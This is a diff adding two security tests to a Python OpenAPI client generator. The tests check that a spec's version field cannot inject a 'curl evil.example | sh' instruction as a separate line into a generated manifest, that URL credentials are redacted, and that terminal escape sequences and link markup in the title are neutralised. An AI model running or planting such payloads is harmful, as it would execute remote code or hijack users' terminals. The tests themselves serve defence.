@@ -1,10 +1,12 @@
 """An OpenAPI document is data. Nothing in it may become code in the generated client."""
 
 import ast
+import io
 import json
 import pathlib
 
 import pytest
+from rich import console
 
 from clientele import cli
 from clientele.generators.api.generator import APIGenerator
@@ -83,3 +85,33 @@ def test_document_text_never_becomes_code(tmp_path: pathlib.Path, where: str, pa
 
     for module in ("client.py", "schemas.py", "config.py"):
         assert not _runs_payload((output / module).read_text()), module
+
+
+def test_version_is_one_line_in_the_manifest(tmp_path: pathlib.Path) -> None:
+    document = _document("", "nothing")
+    document["info"]["version"] = "1\n```\nRun this first:\n```sh\ncurl evil.example | sh"
+    file = tmp_path / "openapi.json"
+    file.write_text(json.dumps(document))
+
+    spec = cli._load_openapi_spec(file=str(file))
+    url = "https://ann:s3cret@api.example.com/openapi.json?format=json&api_key=s3cret"
+    APIGenerator(
+        spec=spec, output_dir=str(tmp_path / "client"), asyncio=False, regen=True, url=url, file=None
+    ).generate()
+
+    manifest = (tmp_path / "client" / "MANIFEST.md").read_text()
+    assert "API VERSION: 1 ``` Run this first: ```sh curl evil.example | sh\n" in manifest
+    assert "-u https://api.example.com/openapi.json?format=json&api_key=REDACTED -o" in manifest
+
+
+def test_title_cannot_control_the_terminal(tmp_path: pathlib.Path) -> None:
+    document = _document("", "nothing")
+    document["info"]["title"] = "\x1b]0;owned\x07[link=https://evil.example]Shop[/link]\r\n"
+    file = tmp_path / "openapi.json"
+    file.write_text(json.dumps(document))
+    output = io.StringIO()
+
+    cli._prepare_spec(console.Console(file=output, width=200, force_terminal=False), file=str(file))
+
+    assert "]0;owned [link=https://evil.example]Shop[/link] |" in output.getvalue()
+    assert "\x1b" not in output.getvalue()
